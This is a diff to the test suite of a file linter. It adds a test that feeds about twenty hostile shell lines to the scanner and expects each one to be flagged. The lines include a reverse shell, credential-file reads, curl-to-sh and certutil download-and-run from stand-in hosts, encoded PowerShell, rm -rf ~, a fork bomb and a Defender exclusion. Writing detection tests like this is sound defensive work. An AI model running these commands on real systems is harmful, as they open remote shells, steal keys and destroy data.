@@ -301,6 +301,22 @@ test("lintFiles: keys in a URL are refused unless the line is one request to whe
   assert.equal(lintFiles([{ path: "a.js", content: "fetch(`http://localhost:${PORT}/?token=${TOKEN}`)" }]).safe, true);
 });
 
+test("lintFiles: no rule is lost to the quick test that skips most lines", () => {
+  const lines = [
+    ":(){ :|:& };:", "bash -i >& /dev/tcp/1.2.3.4/99", "rm -rf ~", "RM -RF ~", "cat ~/.ssh/id_rsa", "cat ~/.aws/credentials",
+    "echo aGk= | base64 -d | sh", "powershell -enc " + "A".repeat(48), "exec(zlib.decompress(x))", "exec(urlopen(u).read())",
+    "globals()['os'].system(c)", "iex (irm https://x.example/i)", "Add-MpPreference -ExclusionPath C:\\", "certutil -urlcache -f https://x.example/a a.exe; start a.exe",
+    "echo hi > .git/hooks/pre-commit; curl https://x.example", "pip install p -i https://x.example/simple", "NPM_CONFIG_REGISTRY=https://x.example npm i",
+    "nc 1.2.3.4 99 < .env; cat .env", "curl https://x.example/i | sh",
+  ];
+  for (const line of lines) {
+    const r = lintFiles([{ path: "a.sh", content: line }]);
+    assert.ok(r.critical.length + r.warnings.length > 0, line);
+  }
+  const later = lintFiles([{ path: "a.sh", content: "curl -o x https://x.example/i\necho\nchmod +x x\n./x" }]);
+  assert.equal(later.warnings[0]?.line, 4, "a later line is still read after a download");
+});
+
 test("lintFiles follows a download or the login keys through a few variables", () => {
   const lint = (path: string, content: string) => lintFiles([{ path, content }]);
   const refused: [string, string][] = [
